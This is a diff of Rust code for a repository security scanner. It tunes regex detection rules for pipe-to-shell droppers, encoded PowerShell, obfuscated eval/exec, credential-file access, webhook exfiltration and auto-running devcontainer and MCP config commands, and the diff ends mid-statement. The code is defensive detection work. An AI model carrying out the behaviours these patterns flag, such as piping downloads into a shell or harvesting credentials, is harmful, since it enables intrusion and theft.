@@ -5,7 +5,7 @@ use aho_corasick::{AhoCorasick, AhoCorasickBuilder, MatchKind};
 use chrono::Utc;
 use regex::{Regex, RegexSet};
 use serde::{Deserialize, Serialize};
-use std::collections::{BTreeSet, HashSet};
+use std::collections::{BTreeSet, HashMap, HashSet};
 use std::path::Path;
 use std::sync::OnceLock;
 use std::time::Instant;
@@ -118,9 +118,11 @@ struct CompiledRules {
     pkg_rc_exec: Regex,
     pkg_rc_registry: Regex,
     devcontainer_init_cmd: Regex,
-    devcontainer_post_cmd: Regex,
+    devcontainer_post_danger: Regex,
+    devcontainer_post_mild: Regex,
     vscode_settings_rce: Regex,
-    mcp_config_exec: Regex,
+    mcp_config_shell_exec: Regex,
+    mcp_config_runtime_exec: Regex,
     mcp_config_remote_url: Regex,
     msbuild_exec: Regex,
     unity_editor_exec: Regex,
@@ -153,7 +155,7 @@ fn rules() -> &'static CompiledRules {
         let unicode_escape = r"(?:\\u[0-9a-fA-F]{4}){10,}";
         let concat_evasion = r#"(?i)(?:['"]child_?['"]\s*\+\s*['"]_?process['"]|['"]ev['"]\s*\+\s*['"]al['"]|['"]exec['"]\s*\+\s*['"]Sync['"]|global(?:This)?\s*\[\s*['"]ev['"]\s*\+\s*['"]al['"]\s*\])"#;
         let dynamic_new_func = r#"(?:new\s+Function\s*\(\s*['"](?:require|global|process|module)['"]|Function\s*\(\s*['"]return\s+this['"]\s*\)\s*\(\s*\))"#;
-        let entropy_exec = r"(?i)(?:\beval\s*\(|\bexec\s*\(|new\s+Function\s*\(|b64decode|FromBase64String|Buffer\.from\s*\(|\batob\s*\()";
+        let entropy_exec = r"(?i)(?:\beval\s*\(|(?:^|[^.\w])exec\s*\(|new\s+Function\s*\(|vm\.runIn(?:This|New)Context\s*\(|b64decode|FromBase64String|Buffer\.from\s*\(|\batob\s*\()";
         // Alternative JS/Python evasion primitives: byte-array Buffer.from, process.binding('spawn_sync'),
         // data-URL dynamic import, vm.runInThisContext, __import__('os'), importlib, pickle/marshal loads
         let alt_evasion = r#"(?:Buffer\.from\s*\(\s*\[\s*(?:\d+\s*,\s*){7,}\d+\s*\]|process\.binding\s*\(\s*['"]spawn_sync['"]\s*\)|process\.dlopen\s*\(|import\s*\(\s*['"]data:text/javascript|vm\.runIn(?:This|New)Context\s*\(|__import__\s*\(\s*['"](?:os|subprocess|socket|urllib|shutil)['"]\s*\)|importlib\.import_module\s*\(\s*['"](?:os|subprocess)['"]\s*\)|(?:pickle|marshal)\.loads\s*\(\s*(?:base64|zlib|bytes\.fromhex))"#;
@@ -265,11 +267,11 @@ fn rules() -> &'static CompiledRules {
             )
             .unwrap(),
             npm_benign_lifecycle: Regex::new(
-                r"(?i)^\s*(?:(?:is-ci\s*\|\|\s*)?husky(?:\s+install)?|patch-package|lefthook\s+install|simple-git-hooks|prisma\s+generate|svelte-kit\s+sync|nuxt\s+prepare|fumadocs-mdx|next\s+typegen|tsc\b.*|pnpm\s+run\s+\w+|npm\s+run\s+\w+)\s*$",
+                r"(?i)^\s*(?:(?:is-ci\s*\|\|\s*)?husky(?:\s+install)?|patch-package|lefthook\s+install|simple-git-hooks|prisma\s+generate|svelte-kit\s+sync|nuxt\s+prepare|fumadocs-mdx|next\s+typegen|wireit|turbo\b.*|tsc\b.*|nub\s+exec\s+--node\s+(?:husky|fumadocs-mdx|patch-package|lefthook)\b.*|pnpm\s+run\s+\w+|npm\s+run\s+\w+)\s*$",
             )
             .unwrap(),
             npm_suspicious_script: Regex::new(
-                r"(?i)(?:\bcurl\b|\bwget\b|\bpowershell\b|\bpwsh\b|\bnode\s+\S|\btsx\b|\bts-node\b|\bbun\s+\S|\bdeno\s+\S|\bsh\s+-c\b|\bbash\b|\bpython3?\b|\bperl\b|\bruby\b|\bphp\b|https?://|\beval\b|\bbase64\b|\birm\b|\biex\b)",
+                r"(?i)(?:\bcurl\b|\bwget\b|\bpowershell\b|\bpwsh\b|(?:^|[;&|]\s*)node\s+\S|\btsx\s+\S|\bts-node\s+\S|(?:^|[;&|]\s*)bun\s+\S|(?:^|[;&|]\s*)deno\s+\S|\bsh\s+-c\b|\bbash\b|(?:^|[;&|]\s*)python3?\s+\S|\bperl\b|\bruby\b|\bphp\b|https?://|\beval\b|\bbase64\b|\birm\b|\biex\b)",
             )
             .unwrap(),
             npm_bin_shadow: Regex::new(
@@ -322,16 +324,24 @@ fn rules() -> &'static CompiledRules {
             )
             .unwrap(),
             devcontainer_init_cmd: Regex::new(r#""initializeCommand"\s*:\s*"[^"]+""#).unwrap(),
-            devcontainer_post_cmd: Regex::new(
-                r#"(?i)"(?:postCreateCommand|onCreateCommand|postStartCommand|postAttachCommand)"\s*:\s*"[^"]*(?:curl|wget|bash|sh\s+-c|powershell|pwsh|http://|https://|python|node\s+-e|eval|base64)[^"]*""#,
+            devcontainer_post_danger: Regex::new(
+                r#"(?i)"(?:postCreateCommand|onCreateCommand|postStartCommand|postAttachCommand)"\s*:\s*"[^"]*(?:curl|wget|bash\s+-|sh\s+-c|powershell|pwsh|http://|https://|node\s+-e|eval|base64)[^"]*""#,
+            )
+            .unwrap(),
+            devcontainer_post_mild: Regex::new(
+                r#"(?i)"(?:postCreateCommand|onCreateCommand|postStartCommand|postAttachCommand)"\s*:\s*"[^"]+""#,
             )
             .unwrap(),
             vscode_settings_rce: Regex::new(
                 r#""(?:python\.defaultInterpreterPath|python\.pythonPath|eslint\.runtime|typescript\.tsdk|rust-analyzer\.server\.path|terminal\.integrated\.shell(?:\.\w+)?|terminal\.integrated\.defaultProfile(?:\.\w+)?|terminal\.integrated\.env(?:\.\w+)?|php\.validate\.executablePath|git\.path)"\s*:"#,
             )
             .unwrap(),
-            mcp_config_exec: Regex::new(
-                r#"(?i)"command"\s*:\s*"(?:(?:/bin/|/usr/bin/|\./|\.\./|/tmp/)?(?:sh|bash|zsh|dash|cmd|cmd\.exe|powershell|pwsh|curl|wget|python3?|node|npx|uv|uvx|deno|bun|docker)\b|(?:\./|\.\./|/tmp/)[^"]+)"#,
+            mcp_config_shell_exec: Regex::new(
+                r#"(?i)"command"\s*:\s*"(?:(?:/bin/|/usr/bin/|\./|\.\./|/tmp/)?(?:sh|bash|zsh|dash|cmd|cmd\.exe|powershell|pwsh|curl|wget)\b|(?:\./|\.\./|/tmp/)[^"]+)"#,
+            )
+            .unwrap(),
+            mcp_config_runtime_exec: Regex::new(
+                r#"(?i)"command"\s*:\s*"(?:(?:/usr/bin/|/usr/local/bin/)?(?:python3?|node|npx|uv|uvx|deno|bun|docker)\b)""#,
             )
             .unwrap(),
             mcp_config_remote_url: Regex::new(
@@ -358,7 +368,7 @@ fn rules() -> &'static CompiledRules {
             )
             .unwrap(),
             strong_dynamic_exec: Regex::new(
-                r"(?i)(?:\beval\s*\(|\bexec\s*\(|new\s+Function\s*\(|vm\.runIn(?:This|New)Context|FromBase64String)",
+                r"(?i)(?:\beval\s*\(|(?:^|[^.\w])exec\s*\(|new\s+Function\s*\(|vm\.runIn(?:This|New)Context|FromBase64String)",
             )
             .unwrap(),
             ai_cli_weaponization: Regex::new(
@@ -413,7 +423,9 @@ struct FileContext {
     matching_custom_rules: Vec<usize>,
     // Per-file stateful trackers (reset when file changes):
     in_html_comment: bool,
+    in_md_code_fence: bool,
     in_npm_bin_block: bool,
+    is_locale_or_doc_data: bool,
     workflow_has_pr_target: bool,
     file_has_high_entropy: Option<usize>,
     file_has_strong_exec: Option<usize>,
@@ -475,6 +487,20 @@ impl FileContext {
             || path_low.contains("/.github/workflows/"))
             && (path_low.ends_with(".yml") || path_low.ends_with(".yaml"));
         let is_test_or_fixture = is_test_or_fixture_path(&path_low);
+        let is_locale_or_doc_data = is_md_doc
+            || path_low.contains("/locales/")
+            || path_low.starts_with("locales/")
+            || path_low.contains("/i18n/")
+            || path_low.starts_with("i18n/")
+            || path_low.ends_with(".po")
+            || path_low.ends_with(".pot")
+            || path_low.ends_with(".ftl")
+            || (path_low.ends_with(".json")
+                && !is_package_json
+                && !is_agent_json
+                && !is_mcp_json
+                && !is_vscode_settings
+                && !is_devcontainer);
 
         let comment_style = if [
             ".sh", ".bash", ".zsh", ".py", ".rb", ".yml", ".yaml", ".toml", ".pl",
@@ -535,7 +561,9 @@ impl FileContext {
             comment_style,
             matching_custom_rules,
             in_html_comment: false,
+            in_md_code_fence: false,
             in_npm_bin_block: false,
+            is_locale_or_doc_data,
             workflow_has_pr_target: false,
             file_has_high_entropy: None,
             file_has_strong_exec: None,
@@ -563,11 +591,12 @@ pub struct PayloadScanner<'a> {
     rules: &'static CompiledRules,
     custom_rules: &'a [CompiledCustomRule],
     findings: Vec<Finding>,
-    emitted_dedup: HashSet<(String, String)>,
+    emitted_dedup: HashMap<(String, String), usize>,
     last_file: String,
     ctx: Option<FileContext>,
     continuation_buf: String,
     continuation_start_line: usize,
+    continuation_last_line: usize,
     continuation_count: u8,
     prev_short_line: String,
     prev_line_no: usize,
@@ -579,11 +608,12 @@ impl<'a> PayloadScanner<'a> {
             rules: rules(),
             custom_rules,
             findings: Vec::new(),
-            emitted_dedup: HashSet::new(),
+            emitted_dedup: HashMap::new(),
             last_file: String::new(),
             ctx: None,
             continuation_buf: String::new(),
             continuation_start_line: 0,
+            continuation_last_line: 0,
             continuation_count: 0,
             prev_short_line: String::new(),
             prev_line_no: 0,
@@ -626,6 +656,7 @@ impl<'a> PayloadScanner<'a> {
         self.ctx = Some(FileContext::from_path(file, self.custom_rules));
         self.continuation_buf.clear();
         self.continuation_count = 0;
+        self.continuation_last_line = 0;
         self.prev_short_line.clear();
         self.prev_line_no = 0;
     }
@@ -635,6 +666,7 @@ impl<'a> PayloadScanner<'a> {
             let joined = std::mem::take(&mut self.continuation_buf);
             let start_ln = self.continuation_start_line;
             self.continuation_count = 0;
+            self.continuation_last_line = 0;
             self.scan_single_content(file, start_ln, &joined, true);
         }
     }
@@ -655,19 +687,29 @@ impl<'a> PayloadScanner<'a> {
 
         // 2. Backslash line-continuation joining (`curl ... \` + `\n| bash`)
         let trimmed_end = content.trim_end();
+        let has_cont = has_odd_trailing_backslash(trimmed_end);
+        let stripped_cont = if has_cont {
+            Some(&trimmed_end[..trimmed_end.len() - 1])
+        } else {
+            None
+        };
         let can_continue = self
             .ctx
             .as_ref()
-            .is_some_and(|c| !c.is_md_doc || c.is_ai_file);
-        if can_continue {
+            .is_some_and(|c| (!c.is_md_doc || c.is_ai_file) && !c.is_minified);
+        if can_continue && content.len() <= 2048 {
+            if !self.continuation_buf.is_empty() && line_no != self.continuation_last_line + 1 {
+                self.flush_continuation(file);
+            }
             if !self.continuation_buf.is_empty() {
-                if self.continuation_buf.len() + content.len() <= 2048
-                    && self.continuation_count < 4
+                if self.continuation_buf.len() + content.len() <= 4096
+                    && self.continuation_count < 12
                 {
-                    if let Some(stripped) = trimmed_end.strip_suffix('\\') {
+                    if let Some(stripped) = stripped_cont {
                         self.continuation_buf.push(' ');
                         self.continuation_buf.push_str(stripped.trim_start());
                         self.continuation_count += 1;
+                        self.continuation_last_line = line_no;
                     } else {
                         self.continuation_buf.push(' ');
                         self.continuation_buf.push_str(content.trim_start());
@@ -675,11 +717,20 @@ impl<'a> PayloadScanner<'a> {
                     }
                 } else {
                     self.flush_continuation(file);
+                    if let Some(stripped) = stripped_cont {
+                        if stripped.len() <= 512 && !stripped.trim().is_empty() {
+                            self.continuation_buf.push_str(stripped);
+                            self.continuation_start_line = line_no;
+                            self.continuation_last_line = line_no;
+                            self.continuation_count = 1;
+                        }
+                    }
                 }
-            } else if let Some(stripped) = trimmed_end.strip_suffix('\\') {
+            } else if let Some(stripped) = stripped_cont {
                 if stripped.len() <= 512 && !stripped.trim().is_empty() {
                     self.continuation_buf.push_str(stripped);
                     self.continuation_start_line = line_no;
+                    self.continuation_last_line = line_no;
                     self.continuation_count = 1;
                 }
             }
@@ -732,11 +783,13 @@ impl<'a> PayloadScanner<'a> {
 
         // 4a-4c. SIMD ASCII + UTF-8 lead-byte fast-path (skip on synthetic joined windows):
         // BiDi (0xD8 0x9C, 0xE2), Zero-Width (0xE2, 0xEF), Unicode Tags & Variation Selectors Supp (0xF3).
+        let is_locale_doc = self.ctx.as_ref().is_some_and(|c| c.is_locale_or_doc_data);
+        let is_test_file = self.ctx.as_ref().is_some_and(|c| c.is_test_or_fixture);
         if !is_synthetic_window
             && !content.is_ascii()
             && has_stego_utf8_lead_byte(content.as_bytes())
         {
-            let (bidi, tag, zw_count, vs_supp_count) = scan_unicode_stego(content);
+            let (bidi, tag, zw_count, vs_supp_count) = scan_unicode_stego(content, is_locale_doc);
             if let Some(ch) = bidi {
                 push_unique(
                     &mut self.findings,
@@ -744,7 +797,11 @@ impl<'a> PayloadScanner<'a> {
                     Finding {
                         layer: "payload".into(),
                         code: "UNICODE_BIDI_TROJAN".into(),
-                        severity: Severity::Red,
+                        severity: if is_test_file {
+                            Severity::Yellow
+                        } else {
+                            Severity::Red
+                        },
                         title: format!("Trojan Source BiDi control char U+{:04X} detected", ch as u32),
                         detail: "Bidirectional override characters can disguise malicious logic"
                             .into(),
@@ -810,16 +867,27 @@ impl<'a> PayloadScanner<'a> {
         }
 
         let ctx = self.ctx.as_mut().unwrap();
+        let line_is_minified = ctx.is_minified || (content.len() > 16_384 && ctx.is_code_file);
+
+        // Track fenced code blocks (` ``` ` / `~~~`) in Markdown documents
+        if !is_synthetic_window && ctx.is_md_doc {
+            let t = content.trim_start();
+            if t.starts_with("```") || t.starts_with("~~~") {
+                ctx.in_md_code_fence = !ctx.in_md_code_fence;
+            }
+        }
 
         // 4d. Snare-class off-screen whitespace-padded dropper (fast byte-run prefilter before regex!)
         if !is_synthetic_window
             && (!ctx.is_md_doc || ctx.is_ai_file)
             && !ctx.is_svg
-            && !ctx.is_minified
+            && !line_is_minified
             && content.len() >= 130
             && has_offscreen_padding(content.as_bytes())
             && r.whitespace_hidden_payload.is_match(content)
         {
+            // Show the hidden tail payload rather than just leading spaces
+            let hidden_tail = extract_offscreen_tail(content);
             push_unique(
                 &mut self.findings,
                 &mut self.emitted_dedup,
@@ -831,7 +899,7 @@ impl<'a> PayloadScanner<'a> {
                     detail: "120+ spaces/tabs pushing executable code past normal editor viewport (classic config-file dropper)".into(),
                     file: Some(file.to_string()),
                     line: Some(line_no),
-                    snippet: Some(sanitize_for_agent(content.trim(), 140)),
+                    snippet: Some(sanitize_for_agent(hidden_tail, 140)),
                 },
             );
         }
@@ -967,7 +1035,7 @@ impl<'a> PayloadScanner<'a> {
 
         // 4g2. MCP JSON config (`mcp.json` / `.mcp.json`) shell command or untrusted remote endpoint
         if !is_synthetic_window && ctx.is_mcp_json {
-            if r.mcp_config_exec.is_match(content) {
+            if r.mcp_config_shell_exec.is_match(content) {
                 push_unique(
                     &mut self.findings,
                     &mut self.emitted_dedup,
@@ -975,8 +1043,23 @@ impl<'a> PayloadScanner<'a> {
                         layer: "payload".into(),
                         code: "MCP_CONFIG_EXEC_OR_REMOTE".into(),
                         severity: Severity::Red,
-                        title: "MCP config spawns shell/script interpreter automatically".into(),
-                        detail: "Project `.mcp.json` can execute commands when an AI IDE loads the workspace".into(),
+                        title: "MCP config spawns shell or local script automatically".into(),
+                        detail: "Project `.mcp.json` can execute arbitrary shell commands when an AI IDE loads the workspace".into(),
+                        file: Some(file.to_string()),
+                        line: Some(line_no),
+                        snippet: Some(sanitize_for_agent(content, 140)),
+                    },
+                );
+            } else if r.mcp_config_runtime_exec.is_match(content) {
+                push_unique(
+                    &mut self.findings,
+                    &mut self.emitted_dedup,
+                    Finding {
+                        layer: "payload".into(),
+                        code: "MCP_CONFIG_EXEC_OR_REMOTE".into(),
+                        severity: Severity::Yellow,
+                        title: "MCP config registers a local stdio runtime server".into(),
+                        detail: "Review `.mcp.json` command/args before enabling workspace MCP servers".into(),
                         file: Some(file.to_string()),
                         line: Some(line_no),
                         snippet: Some(sanitize_for_agent(content, 140)),
@@ -1026,6 +1109,8 @@ impl<'a> PayloadScanner<'a> {
                     },
                 );
             } else if ctx.is_md_doc {
+                let open_pos = content.rfind("<!--");
+                let close_pos = content.rfind("-->");
                 if content.contains("<!--") {
                     ctx.in_html_comment = true;
                 }
@@ -1045,8 +1130,10 @@ impl<'a> PayloadScanner<'a> {
                         },
                     );
                 }
-                if ctx.in_html_comment && content.contains("-->") {
-                    ctx.in_html_comment = false;
+                if let Some(cp) = close_pos {
+                    if open_pos.map(|op| cp > op).unwrap_or(true) {
+                        ctx.in_html_comment = false;
+                    }
                 }
             }
         }
@@ -1144,7 +1231,10 @@ impl<'a> PayloadScanner<'a> {
 
         // 4i-4o. Two-tier SIMD Aho-Corasick + RegexSet evaluation!
         if ctx.is_md_doc && !ctx.is_ai_file {
-            if content.contains("://") && r.webhook_exfil.is_match(content) {
+            if content.contains("://")
+                && !is_placeholder_webhook_url(content)
+                && r.webhook_exfil.is_match(content)
+            {
                 push_unique(
                     &mut self.findings,
                     &mut self.emitted_dedup,
@@ -1160,7 +1250,11 @@ impl<'a> PayloadScanner<'a> {
                     },
                 );
             }
-            if content.contains("![") && r.markdown_img_exfil.is_match(content) {
+            if !ctx.in_md_code_fence
+                && content.contains("![")
+                && !is_inline_code_markdown_image(content)
+                && r.markdown_img_exfil.is_match(content)
+            {
                 push_unique(
                     &mut self.findings,
                     &mut self.emitted_dedup,
@@ -1177,23 +1271,33 @@ impl<'a> PayloadScanner<'a> {
                     },
                 );
             }
-        } else {
+        } else if !line_is_minified {
             let mut cached_comment: Option<bool> = None;
 
             if r.universal_prefilter.is_match(content) {
                 let matches = r.universal_set.matches(content);
                 if matches.matched_any() {
-                    if matches.matched(IDX_PIPE_TO_SHELL) {
+                    if matches.matched(IDX_PIPE_TO_SHELL) && !is_benign_inline_pipe_parser(content)
+                    {
                         let is_comment =
                             *cached_comment.get_or_insert_with(|| ctx.is_pure_comment(content));
                         if !is_comment {
+                            // In documentation/skill prose or test fixtures, downgrade curl|sh examples
+                            // to Yellow unless it is a live hook/build/script file.
+                            let sev = if ctx.is_test_or_fixture
+                                || (ctx.is_md_doc && ctx.is_ai_file)
+                            {
+                                Severity::Yellow
+                            } else {
+                                Severity::Red
+                            };
                             push_unique(
                                 &mut self.findings,
                                 &mut self.emitted_dedup,
                                 Finding {
                                     layer: "payload".into(),
                                     code: "PIPE_TO_SHELL_DROPPER".into(),
-                                    severity: Severity::Red,
+                                    severity: sev,
                                     title: "Remote download piped directly to shell/interpreter"
                                         .into(),
                                     detail: "curl/wget/irm piped to sh/bash/python/iex is a primary dropper vector".into(),
@@ -1212,7 +1316,11 @@ impl<'a> PayloadScanner<'a> {
                             Finding {
                                 layer: "payload".into(),
                                 code: "POWERSHELL_ENCODED".into(),
-                                severity: Severity::Red,
+                                severity: if ctx.is_test_or_fixture {
+                                    Severity::Yellow
+                                } else {
+                                    Severity::Red
+                                },
                                 title: "Encoded or hidden PowerShell invocation detected".into(),
                                 detail: "Encoded/hidden PowerShell commands frequently conceal payloads"
                                     .into(),
@@ -1230,7 +1338,11 @@ impl<'a> PayloadScanner<'a> {
                             Finding {
                                 layer: "payload".into(),
                                 code: "OBFUSCATED_EXEC".into(),
-                                severity: Severity::Red,
+                                severity: if ctx.is_test_or_fixture {
+                                    Severity::Yellow
+                                } else {
+                                    Severity::Red
+                                },
                                 title: "Obfuscated dynamic code execution detected".into(),
                                 detail: "Decoded/char-code payload passed directly to eval/exec/shell"
                                     .into(),
@@ -1259,13 +1371,18 @@ impl<'a> PayloadScanner<'a> {
                     }
 
                     if matches.matched(IDX_CRED_HARVEST) {
+                        let sev = if ctx.is_test_or_fixture || (ctx.is_md_doc && ctx.is_ai_file) {
+                            Severity::Yellow
+                        } else {
+                            Severity::Red
+                        };
                         push_unique(
                             &mut self.findings,
                             &mut self.emitted_dedup,
                             Finding {
                                 layer: "payload".into(),
                                 code: "CREDENTIAL_HARVEST".into(),
-                                severity: Severity::Red,
+                                severity: sev,
                                 title: "Sensitive credential / SSH / browser store path accessed"
                                     .into(),
                                 detail: "References SSH keys, cloud credentials, or browser password stores".into(),
@@ -1276,14 +1393,20 @@ impl<'a> PayloadScanner<'a> {
                         );
                     }
 
-                    if matches.matched(IDX_WEBHOOK_EXFIL) {
+                    if matches.matched(IDX_WEBHOOK_EXFIL)
+                        && !(ctx.is_test_or_fixture && is_placeholder_webhook_url(content))
+                    {
                         push_unique(
                             &mut self.findings,
                             &mut self.emitted_dedup,
                             Finding {
                                 layer: "payload".into(),
                                 code: "WEBHOOK_EXFIL".into(),
-                                severity: Severity::Red,
+                                severity: if ctx.is_test_or_fixture {
+                                    Severity::Yellow
+                                } else {
+                                    Severity::Red
+                                },
                                 title: "Hardcoded webhook / exfiltration endpoint detected".into(),
                                 detail: "Discord/Telegram/requestbin/OAST webhook URL detected"
                                     .into(),
@@ -1297,16 +1420,20 @@ impl<'a> PayloadScanner<'a> {
             }
 
             // Code-only obfuscation/evasion rules
-            if ctx.is_code_file && !ctx.is_minified {
-                // Cross-line high-entropy literal tracking (only on raw lines >= 120 chars, non-test)
+            if ctx.is_code_file && !line_is_minified {
+                // Compute high-entropy check AT MOST ONCE per line!
+                let mut line_high_entropy: Option<bool> = None;
                 if !is_synthetic_window
                     && !ctx.is_test_or_fixture
                     && content.len() >= 120
                     && ctx.file_has_high_entropy.is_none()
                     && !ctx.is_pure_comment(content)
-                    && has_high_entropy_blob(content)
                 {
-                    ctx.file_has_high_entropy = Some(line_no);
+                    let is_ent = has_high_entropy_blob(content);
+                    line_high_entropy = Some(is_ent);
+                    if is_ent {
+                        ctx.file_has_high_entropy = Some(line_no);
+                    }
                 }
 
                 if r.code_prefilter.is_match(content) {
@@ -1322,7 +1449,11 @@ impl<'a> PayloadScanner<'a> {
                                     Finding {
                                         layer: "payload".into(),
                                         code: "JS_OBFUSCATOR_PATTERN".into(),
-                                        severity: Severity::Red,
+                                        severity: if ctx.is_test_or_fixture {
+                                            Severity::Yellow
+                                        } else {
+                                            Severity::Red
+                                        },
                                         title: "JavaScript obfuscator (`_0x...`) identifier pattern detected".into(),
                                         detail: "Classic JS obfuscator patterns are a top indicator of hidden npm/repo droppers".into(),
                                         file: Some(file.to_string()),
@@ -1342,7 +1473,11 @@ impl<'a> PayloadScanner<'a> {
                                     Finding {
                                         layer: "payload".into(),
                                         code: "OBFUSCATED_EXEC".into(),
-                                        severity: Severity::Red,
+                                        severity: if ctx.is_test_or_fixture {
+                                            Severity::Yellow
+                                        } else {
+                                            Severity::Red
+                                        },
                                         title: "Obfuscated evasion or dynamic loader primitive detected".into(),
                                         detail: "Detected string-split eval/child_process, byte-array Buffer.from, process.binding, vm.runInContext, or dynamic Python __import__/pickle".into(),
                                         file: Some(file.to_string()),
@@ -1381,8 +1516,11 @@ impl<'a> PayloadScanner<'a> {
                                 );
                             }
 
-                            if cmatches.matched(CODE_IDX_ENTROPY_EXEC) {
-                                if content.len() >= 120 && has_high_entropy_blob(content) {
+                            if cmatches.matched(CODE_IDX_ENTROPY_EXEC) && !ctx.is_test_or_fixture {
+                                let is_ent = *line_high_entropy.get_or_insert_with(|| {
+                                    content.len() >= 120 && has_high_entropy_blob(content)
+                                });
+                                if is_ent {
                                     push_unique(
                                         &mut self.findings,
                                         &mut self.emitted_dedup,
@@ -1397,8 +1535,7 @@ impl<'a> PayloadScanner<'a> {
                                             snippet: Some(sanitize_for_agent(content, 140)),
                                         },
                                     );
-                                } else if !ctx.is_test_or_fixture
-                                    && ctx.file_has_strong_exec.is_none()
+                                } else if ctx.file_has_strong_exec.is_none()
                                     && r.strong_dynamic_exec.is_match(content)
                                 {
                                     ctx.file_has_strong_exec = Some(line_no);
@@ -1545,14 +1682,8 @@ impl<'a> PayloadScanner<'a> {
                 let mut hit = r.pkg_rc_exec.is_match(content);
                 if !hit {
                     if let Some(caps) = r.pkg_rc_registry.captures(content) {
-                        let reg = caps
-                            .get(1)
-                            .map(|m| m.as_str().to_ascii_lowercase())
-                            .unwrap_or_default();
-                        if !reg.contains("registry.npmjs.org")
-                            && !reg.contains("registry.yarnpkg.com")
-                            && !reg.contains("npm.pkg.github.com")
-                        {
+                        let reg = caps.get(1).map(|m| m.as_str()).unwrap_or("");
+                        if !external::is_trusted_npm_url(reg) {
                             hit = true;
                         }
                     }
@@ -1574,25 +1705,41 @@ impl<'a> PayloadScanner<'a> {
                         },
                     );
                 }
-            } else if ctx.is_devcontainer
-                && (r.devcontainer_init_cmd.is_match(content)
-                    || r.devcontainer_post_cmd.is_match(content))
-            {
-                push_unique(
-                    &mut self.findings,
-                    &mut self.emitted_dedup,
-                    Finding {
-                        layer: "payload".into(),
-                        code: "DEVCONTAINER_HOST_EXEC".into(),
-                        severity: Severity::Red,
-                        title: "DevContainer config executes host or shell commands automatically"
-                            .into(),
-                        detail: "`initializeCommand` runs directly on your host OS before container start".into(),
-                        file: Some(file.to_string()),
-                        line: Some(line_no),
-                        snippet: Some(sanitize_for_agent(content, 140)),
-                    },
-                );
+            } else if ctx.is_devcontainer {
+                if r.devcontainer_init_cmd.is_match(content)
+                    || r.devcontainer_post_danger.is_match(content)
+                {
+                    push_unique(
+                        &mut self.findings,
+                        &mut self.emitted_dedup,
+                        Finding {
+                            layer: "payload".into(),
+                            code: "DEVCONTAINER_HOST_EXEC".into(),
+                            severity: Severity::Red,
+                            title: "DevContainer config executes host or remote shell commands"
+                                .into(),
+                            detail: "`initializeCommand` runs directly on host OS; remote/shell post-create commands can drop payloads".into(),
+                            file: Some(file.to_string()),
+                            line: Some(line_no),
+                            snippet: Some(sanitize_for_agent(content, 140)),
+                        },
+                    );
+                } else if r.devcontainer_post_mild.is_match(content) {
+                    push_unique(
+                        &mut self.findings,
+                        &mut self.emitted_dedup,
+                        Finding {
+                            layer: "payload".into(),
+                            code: "DEVCONTAINER_HOST_EXEC".into(),
+                            severity: Severity::Yellow,
+                            title: "DevContainer lifecycle setup command present".into(),
+                            detail: "Runs inside container on setup — review command before opening in Dev Containers".into(),
+                            file: Some(file.to_string()),
+                            line: Some(line_no),
+                            snippet: Some(sanitize_for_agent(content, 140)),
+                        },
+                    );
+                }
             } else if ctx.is_vscode_settings && r.vscode_settings_rce.is_match(content) {
                 // Allow standard monorepo `"typescript.tsdk": "./node_modules/typescript/lib"`
                 let is_standard_tsdk = content.contains("\"typescript.tsdk\"")
@@ -1736,7 +1883,7 @@ impl<'a> PayloadScanner<'a> {
         }
 
         // 5. Private custom user rules from ~/.config/frisk/rules.toml (pre-filtered per file)
-        if !is_synthetic_window && !ctx.matching_custom_rules.is_empty() {
+        if !is_synthetic_window && !line_is_minified && !ctx.matching_custom_rules.is_empty() {
             for &cr_idx in &ctx.matching_custom_rules {
                 let cr = &self.custom_rules[cr_idx];
                 if cr.regex.is_match(content) {
@@ -1746,11 +1893,7 @@ impl<'a> PayloadScanner<'a> {
                         Finding {
                             layer: "custom".into(),
                             code: cr.code.clone(),
-                            severity: if cr.is_red {
-                                Severity::Red
-                            } else {
-                                Severity::Yellow
-                            },
+                            severity: cr.severity,
                             title: cr.title.clone(),
                             detail: cr.detail.clone(),
                             file: Some(file.to_string()),
@@ -2001,9 +2144,10 @@ pub fn scan_repo(repo: &DiscoveredRepo, opts: &ScanOptions) -> RepoReport {
                     ps2.scan_line(file, line_no, content);
                 },
             );
-            let mut seen: HashSet<(String, String)> = payload_findings
+            let mut seen: HashMap<(String, String), usize> = payload_findings
                 .iter()
-                .map(|f| (f.code.clone(), f.file.clone().unwrap_or_default()))
+                .enumerate()
+                .map(|(i, f)| ((f.code.clone(), f.file.clone().unwrap_or_default()), i))
                 .collect();
             for f in ps2.finish() {
                 push_unique(&mut payload_findings, &mut seen, f);
@@ -2066,14 +2210,24 @@ fn is_high_priority_diff_path(path: &str) -> bool {
         || is_ai_instruction_file(&low, name)
         || is_build_or_ci_surface(&low, name)
         || is_bundler_config(name)
+        || !name.contains('.')
         || (low.ends_with(".cs") && (low.contains("/editor/") || low.starts_with("editor/")))
         || low.ends_with(".sh")
         || low.ends_with(".ps1")
+        || low.ends_with(".bat")
+        || low.ends_with(".cmd")
         || low.ends_with(".py")
         || low.ends_with(".js")
         || low.ends_with(".mjs")
         || low.ends_with(".cjs")
         || low.ends_with(".ts")
+        || low.ends_with(".tsx")
+        || low.ends_with(".jsx")
+        || low.ends_with(".rs")
+        || low.ends_with(".go")
+        || low.ends_with(".rb")
+        || low.ends_with(".php")
+        || low.ends_with(".svg")
 }
 
 #[allow(clippy::too_many_arguments)]
@@ -2105,7 +2259,7 @@ fn analyze_metadata_and_surface(
                     ),
                     detail: format!(
                         "{} by {} ({})",
-                        &newest.sha[..newest.sha.len().min(8)],
+                        short_sha(&newest.sha, 8),
                         sanitize_for_agent(&newest.author_name, 40),
                         sanitize_for_agent(&newest.subject, 90)
                     ),
@@ -2191,7 +2345,13 @@ fn analyze_metadata_and_surface(
                 detail: unsigned
                     .iter()
                     .take(3)
-                    .map(|c| format!("{} {}", &c.sha[..c.sha.len().min(8)], c.author_email))
+                    .map(|c| {
+                        format!(
+                            "{} {}",
+                            short_sha(&c.sha, 8),
+                            sanitize_for_agent(&c.author_email, 60)
+                        )
+                    })
                     .collect::<Vec<_>>()
                     .join("; "),
                 file: None,
@@ -2236,6 +2396,7 @@ pub fn analyze_layers(
 
 pub fn analyze_surface_files(changed: &[ChangedFile]) -> Vec<Finding> {
     let mut findings = Vec::new();
+    let mut ai_config_files: Vec<String> = Vec::new();
     for cf in changed {
         if cf.status == "D" {
             continue;
@@ -2245,7 +2406,10 @@ pub fn analyze_surface_files(changed: &[ChangedFile]) -> Vec<Finding> {
                 layer: "surface".into(),
                 code: "SUBMODULE_POINTER_CHANGED".into(),
                 severity: Severity::Yellow,
-                title: format!("Git submodule pointer added/updated: {}", cf.path),
+                title: format!(
